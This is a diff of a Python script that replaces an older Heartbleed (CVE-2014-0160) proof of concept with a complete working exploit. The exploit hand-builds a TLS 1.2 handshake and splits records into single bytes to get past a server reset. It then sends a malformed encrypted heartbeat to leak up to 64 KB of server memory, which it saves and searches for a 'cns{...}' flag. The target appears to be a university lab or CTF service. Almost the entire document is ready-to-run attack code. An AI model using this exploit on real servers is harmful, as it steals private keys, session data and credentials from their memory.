@@ -1,226 +1,125 @@
 #!/usr/bin/env python3
-# Modified Heartbleed PoC (CVE-2014-0160) - Python 3 + SNI
-# Original: Jared Stafford / Csaba Fitzl
-# Modified for cns-test.idlab.uantwerpen.be:50021
+# Minimal Heartbleed over an established TLS 1.2 session (RSA + AES256-GCM-SHA384).
+import hashlib, hmac, os, re, socket, struct, sys
+from cryptography import x509
+from cryptography.hazmat.primitives.asymmetric.padding import PKCS1v15
+from cryptography.hazmat.primitives.asymmetric.rsa import RSAPublicKey
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
 
-import sys
-import struct
-import socket
-import time
-import select
-import re
-from optparse import OptionParser
+HOST, PORT = 'cns-test.idlab.uantwerpen.be', 50021
+V = b'\x03\x03'  # TLS 1.2 version bytes
 
-options = OptionParser(usage='%prog server [options]', description='Test for SSL heartbeat vulnerability (CVE-2014-0160)')
-options.add_option('-p', '--port', type='int', default=50021, help='TCP port to test (default: 50021)')
-options.add_option('-s', '--sni', type='str', default='legacy.cns.local', help='SNI hostname to send')
-options.add_option('--no-sni', action='store_true', default=False, help='Disable SNI extension')
-
-def h2bin(x):
-    return bytes.fromhex(x.replace(' ', '').replace('\n', ''))
-
-version = []
-version.append(['SSL 3.0', '03 00'])
-version.append(['TLS 1.0', '03 01'])
-version.append(['TLS 1.1', '03 02'])
-version.append(['TLS 1.2', '03 03'])
-
-def p16(n): return struct.pack(">H", n)
-
-def build_sni_ext(hostname):
-    if not hostname:
-        return b''
-    name = hostname.encode()
-    entry = p16(len(name) + 3) + b'\x00' + p16(len(name)) + name
-    return p16(0x0000) + p16(len(entry)) + entry
+# Record content types
+CCS, HANDSHAKE, HEARTBEAT = 20, 22, 24
 
 
-def p24(n):
-    return struct.pack(">I", n)[1:]
+def prf(secret: bytes, label: bytes, seed: bytes, n: int) -> bytes:
+    """TLS 1.2 PRF (P_SHA384, the hash of this cipher suite): expand secret into n bytes."""
+    seed, a, out = label + seed, label + seed, b''
+    while len(out) < n:
+        a = hmac.new(secret, a, hashlib.sha384).digest()
+        out += hmac.new(secret, a + seed, hashlib.sha384).digest()
+    return out[:n]
 
-def build_sni_ext(hostname):
-    name = hostname.encode()
-    entry = p16(len(name) + 3) + b"\x00" + p16(len(name)) + name
-    return p16(0x0000) + p16(len(entry)) + entry
 
-def create_hello(ver_str, sni=None):
-    ver_bytes = h2bin(ver_str)
-    # ClientHello body starting AFTER the version bytes (random + rest)
-    base = h2bin('''
-    53 43 5b 90 9d 9b 72 0b bc  0c bc 2b 92 a8 48 97 cf
-    bd 39 04 cc 16 0a 85 03  90 9f 77 04 33 d4 de 00
-    00 66 c0 14 c0 0a c0 22  c0 21 00 39 00 38 00 88
-    00 87 c0 0f c0 05 00 35  00 84 c0 12 c0 08 c0 1c
-    c0 1b 00 16 00 13 c0 0d  c0 03 00 0a c0 13 c0 09
-    c0 1f c0 1e 00 33 00 32  00 9a 00 99 00 45 00 44
-    c0 0e c0 04 00 2f 00 96  00 41 c0 11 c0 07 c0 0c
-    c0 02 00 05 00 04 00 15  00 12 00 09 00 14 00 11
-    00 08 00 06 00 03 00 ff  01 00 00 49 00 0b 00 04
-    03 00 01 02 00 0a 00 34  00 32 00 0e 00 0d 00 19
-    00 0b 00 0c 00 18 00 09  00 0a 00 16 00 17 00 08
-    00 06 00 07 00 14 00 15  00 04 00 05 00 12 00 13
-    00 01 00 02 00 03 00 0f  00 10 00 11 00 23 00 00
-    00 0f 00 01 01
-    ''')
+def recvn(n: int) -> bytes:
+    """Read exactly n bytes from the socket."""
+    b = b''
+    while len(b) < n:
+        b += s.recv(n - len(b)) or sys.exit('closed')
+    return b
 
-    if sni:
-        idx = base.find(b'\x00\x49')
-        if idx != -1:
-            ext_len = struct.unpack(">H", base[idx:idx + 2])[0]
-            ext_data = base[idx + 2:idx + 2 + ext_len]
-            rest = base[idx + 2 + ext_len:]
-            new_ext_data = ext_data + build_sni_ext(sni)
-            base = base[:idx] + p16(len(new_ext_data)) + new_ext_data + rest
 
-    body = ver_bytes + base  # <-- VERSION BYTES RESTORED
-    hs = b'\x01' + p24(len(body)) + body
-    rec = b'\x16' + ver_bytes + p16(len(hs)) + hs
-    return rec
+def recv() -> tuple[int, bytes]:
+    """Read one TLS record: 5-byte header (type, version, length), then the body."""
+    t, _, n = struct.unpack('>BHH', recvn(5))
+    return t, recvn(n)
 
-def create_hb(ver_str):
-    # Heartbeat request, declared payload length 0x4000, actual payload 1 byte
-    hb = h2bin('18 ' + ver_str + ' 00 03 01 40 00')
-    # The original create_hb sends: type=0x18, version, record len=3,
-    # heartbeat type=1, declared length=0x4000, but NO actual payload byte.
-    # That's the classic exploit. Keep it.
-    return hb
 
-def hexdump(s):
-    for b in range(0, len(s), 16):
-        chunk = s[b:b+16]
-        hxdat = ' '.join('%02X' % c for c in chunk)
-        pdat = ''.join(chr(c) if 32 <= c <= 126 else '.' for c in chunk)
-        print('  %04x: %-48s %s' % (b, hxdat, pdat))
+def send(t: int, d: bytes) -> None:
+    """Send one plaintext TLS record."""
+    s.sendall(bytes([t]) + V + struct.pack('>H', len(d)) + d)
 
-def recvall(s, length, timeout=5):
-    endtime = time.time() + timeout
-    rdata = b''
-    remain = length
-    while remain > 0:
-        rtime = endtime - time.time()
-        if rtime < 0:
-            return None
-        r, w, e = select.select([s], [], [], 5)
-        if s in r:
-            data = s.recv(remain)
-            if not data:
-                return None
-            rdata += data
-            remain -= len(data)
-    return rdata
 
-def recvmsg(s):
-    hdr = recvall(s, 5)
-    if hdr is None:
-        print('Unexpected EOF receiving record header - server closed connection')
-        return None, None, None
-    typ, ver, ln = struct.unpack('>BHH', hdr)
-    pay = recvall(s, ln, 10)
-    if pay is None:
-        print('Unexpected EOF receiving record payload - server closed connection')
-        return None, None, None
-    print(' ... received message: type = %d, ver = %04x, length = %d' % (typ, ver, len(pay)))
-    return typ, ver, pay
+s = socket.create_connection((HOST, PORT))
+hs = b''  # handshake transcript, hashed into the Finished message
 
-def find_flag(data):
-    m = re.findall(rb'cns\{[^}]{1,200}\}', data)
-    return m
 
-def hit_hb(s, hb):
-    s.send(hb)
-    while True:
-        typ, ver, pay = recvmsg(s)
-        if typ is None:
-            print('No heartbeat response received, server likely not vulnerable')
-            return False
+def send_hs(t: int, body: bytes) -> None:
+    """Send a handshake message split into 1-byte records.
 
-        if typ == 24:
-            print('Received heartbeat response:')
-            hexdump(pay)
-            if len(pay) > 3:
-                print('WARNING: server returned more data than it should - server is vulnerable!')
-                flags = find_flag(pay)
-                if flags:
-                    print('\n' + '='*60)
-                    for f in set(flags):
-                        print('[FLAG]', f.decode(errors='ignore'))
-                    print('='*60)
-            else:
-                print('Server processed malformed heartbeat, but did not return any extra data.')
-            return True
+    Unsplit, the server resets on any heartbeat reply >= 128 bytes. Why splitting
+    gets past that is unknown (1-2 byte records work, 4 or more don't).
+    """
+    global hs
+    msg = bytes([t]) + len(body).to_bytes(3, 'big') + body  # type + 3-byte length
+    hs += msg
+    for c in msg:
+        send(HANDSHAKE, bytes([c]))
 
-        if typ == 21:
-            print('Received alert:')
-            hexdump(pay)
-            print('Server returned error, likely not vulnerable')
-            return False
 
-def main():
-    opts, args = options.parse_args()
-    if len(args) < 1:
-        options.print_help()
-        return
-    host = args[0]
-    sni = None if opts.no_sni else opts.sni
+# --- ClientHello (type 1) ---
+# version, client random, empty session id, one cipher suite (0x009d =
+# TLS_RSA_WITH_AES_256_GCM_SHA384), null compression, heartbeat extension
+# (0x000f, mode 1 = peer allowed to send).
+cr = os.urandom(32)
+ext = b'\x00\x0f\x00\x01\x01'
+send_hs(1, V + cr + b'\x00' + b'\x00\x02\x00\x9d' + b'\x01\x00' + struct.pack('>H', len(ext)) + ext)
 
-    for v in version:
-        print('\n=== Trying ' + v[0] + ' ===')
-        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        s.settimeout(15)
-        print('Connecting...')
-        sys.stdout.flush()
-        try:
-            s.connect((host, opts.port))
-        except Exception as e:
-            print('Connect error:', e)
-            s.close()
-            continue
+# --- ServerHello, Certificate, ServerHelloDone ---
+# Collect the handshake bytes until ServerHelloDone (type 0x0e, empty body).
+buf = b''
+while not buf.endswith(b'\x0e\x00\x00\x00'):
+    buf += recv()[1]
+hs += buf
+sr = buf[6:38]  # server random: after the 4-byte header and 2-byte version
+# The Certificate message (0x0b) follows the ServerHello. Its layout is
+# type(1) len(3) chain_len(3) cert_len(3) cert..., and the first cert is the server's.
+certs = buf[buf.index(b'\x0b', 4 + int.from_bytes(buf[1:4], 'big')):]
+cert = x509.load_der_x509_certificate(certs[10:10 + int.from_bytes(certs[7:10], 'big')])
+pub = cert.public_key()
+assert isinstance(pub, RSAPublicKey)
 
-        print('Sending Client Hello...')
-        sys.stdout.flush()
-        try:
-            s.send(create_hello(v[1], sni=sni))
-        except Exception as e:
-            print('Send error:', e)
-            s.close()
-            continue
+# --- ClientKeyExchange (type 16): pre-master secret, RSA-encrypted to the server ---
+pms = V + os.urandom(46)
+enc = pub.encrypt(pms, PKCS1v15())
+send_hs(16, struct.pack('>H', len(enc)) + enc)
 
-        print('Waiting for Server Hello...')
-        sys.stdout.flush()
+# Key schedule. For AES-GCM the key block is client key, server key, then 4-byte
+# implicit IVs (salts); there are no MAC keys.
+ms = prf(pms, b'master secret', cr + sr, 48)
+kb = prf(ms, b'key expansion', sr + cr, 72)
+ck, sk, civ, siv = kb[:32], kb[32:64], kb[64:68], kb[68:72]
 
-        server_done = False
-        handshake_ok = True
-        while True:
-            typ, ver, pay = recvmsg(s)
-            if typ is None:
-                print('Server closed connection without sending Server Hello.')
-                handshake_ok = False
-                break
-            if typ == 22 and len(pay) > 0 and pay[0] == 0x0E:
-                print('[+] ServerHelloDone received')
-                server_done = True
-                break
-            if typ == 21:
-                print('[-] Alert during handshake:')
-                hexdump(pay)
-                handshake_ok = False
-                break
+seq = 0  # client write sequence number
 
-        if not handshake_ok or not server_done:
-            print('[*] Skipping to next TLS version...')
-            s.close()
-            continue   # <-- KEY FIX: don't proceed to hit_hb
 
-        print('Sending heartbeat request...')
-        sys.stdout.flush()
-        try:
-            vulnerable = hit_hb(s, create_hb(v[1]))
-        except Exception as e:
-            print('Heartbeat error:', e)
-            vulnerable = False
-        s.close()
-        if vulnerable:
-            break
+def send_enc(t: int, d: bytes) -> None:
+    """Send an AES-GCM record: nonce = implicit IV + 8-byte explicit part (the
+    sequence number, sent in the clear); additional data = seq + type + version + length."""
+    global seq
+    n = struct.pack('>Q', seq)
+    send(t, n + AESGCM(ck).encrypt(civ + n, d, n + bytes([t]) + V + struct.pack('>H', len(d))))
+    seq += 1
 
-if __name__ == '__main__':
-    main()
+
+# --- ChangeCipherSpec + Finished (type 0x14, 12 bytes of verify data) ---
+send(CCS, b'\x01')
+send_enc(HANDSHAKE, b'\x14\x00\x00\x0c' + prf(ms, b'client finished', hashlib.sha384(hs).digest(), 12))
+while recv()[0] != HANDSHAKE:  # skip the server's CCS; its Finished follows (not verified)
+    pass
+
+# --- The bug: a heartbeat request (type 1) claiming 0xffff payload bytes but sending none.
+# The server copies 0xffff bytes from its memory into the reply.
+send_enc(HEARTBEAT, b'\x01\xff\xff')
+rseq, leak = 1, b''  # server sequence 0 was its Finished
+# Reply = type(1) + length(2) + payload(0xffff) + padding(16), split over several records
+while len(leak) < 3 + 0xffff + 16:
+    t, d = recv()
+    # d = explicit nonce(8) + ciphertext + tag(16); the additional data holds the plaintext length
+    aad = struct.pack('>QB', rseq, t) + V + struct.pack('>H', len(d) - 24)
+    leak += AESGCM(sk).decrypt(siv + d[:8], d[8:], aad)
+    rseq += 1
+
+open('dump.bin', 'wb').write(leak)
+print(set(re.findall(rb'cns\{[^}]*\}', leak)) or 'no flag, see dump.bin')
